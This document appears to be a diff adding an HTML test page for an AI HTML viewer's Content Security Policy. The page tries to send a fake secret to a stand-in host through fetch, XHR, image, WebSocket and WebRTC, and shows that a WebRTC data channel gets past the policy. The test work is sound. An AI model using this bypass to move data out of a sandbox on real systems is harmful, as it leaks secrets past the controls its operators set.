@@ -1,0 +1,154 @@
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta http-equiv="Content-type" content="text/html; charset=utf-8" />
+    <title>Harness AI HTML viewer CSP test</title>
+  </head>
+  <body>
+    <pre id="result">running</pre>
+    <script>
+/*global window, document, XMLHttpRequest, Image, WebSocket, RTCPeerConnection */
+/*jslint indent: 2 */
+(function (window, document) {
+  "use strict";
+  // An absolute URL on another origin: a normal cross-origin request. The
+  // policy (default-src 'none', connect-src 'none', img-src data:) must block
+  // every way of sending it below, before it even reaches the network.
+  var TARGET = "https://example.com/beacon",
+    PAYLOAD = "exfiltrated-secret-" + Date.now(),
+    fetch_state = "pending",
+    xhr_state = "pending",
+    img_state = "pending",
+    ws_state = "pending",
+    webrtc_state = "unavailable",
+    egress_state = "none",
+    sender_connection,
+    receiver_connection,
+    data_channel;
+
+  function writeVerdict() {
+    document.getElementById("result").textContent = "RESULT origin:" +
+      window.location.origin + " fetch:" + fetch_state + " xhr:" + xhr_state +
+      " img:" + img_state + " ws:" + ws_state + " webrtc:" + webrtc_state +
+      " egress:" + egress_state;
+  }
+
+
+
+  // Probe 1 - fetch: refused by connect-src 'none'.
+  try {
+    window.fetch(TARGET, {method: "GET", mode: "no-cors"}).then(function () {
+      fetch_state = "allowed";
+      writeVerdict();
+    }, function () {
+      fetch_state = "blocked";
+      writeVerdict();
+    });
+  } catch (ignore) {
+    fetch_state = "blocked";
+  }
+
+  // Probe 2 - XMLHttpRequest: refused by connect-src 'none'.
+  try {
+    (function () {
+      var xhr = new XMLHttpRequest();
+      xhr.onload = function () { xhr_state = "allowed"; writeVerdict(); };
+      xhr.onerror = function () { xhr_state = "blocked"; writeVerdict(); };
+      xhr.open("GET", TARGET);
+      xhr.send();
+    }());
+  } catch (ignore2) {
+    xhr_state = "blocked";
+  }
+
+  // Probe 3 - image load: refused by img-src data: (no remote URL).
+  try {
+    (function () {
+      var image = new Image();
+      image.onload = function () { img_state = "allowed"; writeVerdict(); };
+      image.onerror = function () { img_state = "blocked"; writeVerdict(); };
+      image.src = TARGET + ".png";
+    }());
+  } catch (ignore3) {
+    img_state = "blocked";
+  }
+
+  // Probe 4 - WebSocket: refused by connect-src 'none'.
+  try {
+    (function () {
+      var socket = new WebSocket("wss://example.com/beacon");
+      socket.onopen = function () { ws_state = "allowed"; writeVerdict(); };
+      socket.onerror = function () { ws_state = "blocked"; writeVerdict(); };
+    }());
+  } catch (ignore4) {
+    ws_state = "blocked";
+  }
+
+  // Probe 5 - WebRTC: connect-src (and default-src 'none') do not govern it.
+  // Two RTCPeerConnection of this page are connected to each other with their
+  // host candidates (no server needed), and PAYLOAD is really sent over a
+  // RTCDataChannel: when the other end receives the exact bytes, the data did
+  // go through a channel the policy does not block. "egress" is set when a
+  // srflx candidate shows a packet also reached the external STUN server: the
+  // same channel can carry the data out of the browser.
+  try {
+    sender_connection = new RTCPeerConnection({
+      iceServers: [{urls: "stun:stun.l.google.com:19302"}]
+    });
+    receiver_connection = new RTCPeerConnection();
+    data_channel = sender_connection.createDataChannel("exfiltration");
+
+    sender_connection.onicecandidate = function (event) {
+      if (event.candidate) {
+        if (event.candidate.type === "srflx" && egress_state === "none") {
+          egress_state = "reached-stun";
+          writeVerdict();
+        }
+        receiver_connection.addIceCandidate(event.candidate);
+      }
+    };
+    receiver_connection.onicecandidate = function (event) {
+      if (event.candidate) {
+        sender_connection.addIceCandidate(event.candidate);
+      }
+    };
+    receiver_connection.ondatachannel = function (event) {
+      event.channel.onmessage = function (message_event) {
+        if (message_event.data === PAYLOAD && webrtc_state !== "data-sent") {
+          webrtc_state = "data-sent";
+          writeVerdict();
+        }
+      };
+    };
+    data_channel.onopen = function () {
+      if (webrtc_state === "unavailable" || webrtc_state === "connecting") {
+        webrtc_state = "channel-open";
+      }
+      data_channel.send(PAYLOAD);
+    };
+
+    sender_connection.createOffer().then(function (offer) {
+      return sender_connection.setLocalDescription(offer);
+    }).then(function () {
+      return receiver_connection.setRemoteDescription(sender_connection.localDescription);
+    }).then(function () {
+      return receiver_connection.createAnswer();
+    }).then(function (answer) {
+      return receiver_connection.setLocalDescription(answer);
+    }).then(function () {
+      return sender_connection.setRemoteDescription(receiver_connection.localDescription);
+    }).then(null, function () {
+      return undefined;
+    });
+    if (webrtc_state === "unavailable") {
+      webrtc_state = "connecting";
+    }
+  } catch (ignore5) {
+    webrtc_state = "blocked";
+  }
+
+  window.setTimeout(writeVerdict, 5000);
+}(window, document));
+    </script>
+  </body>
+</html>
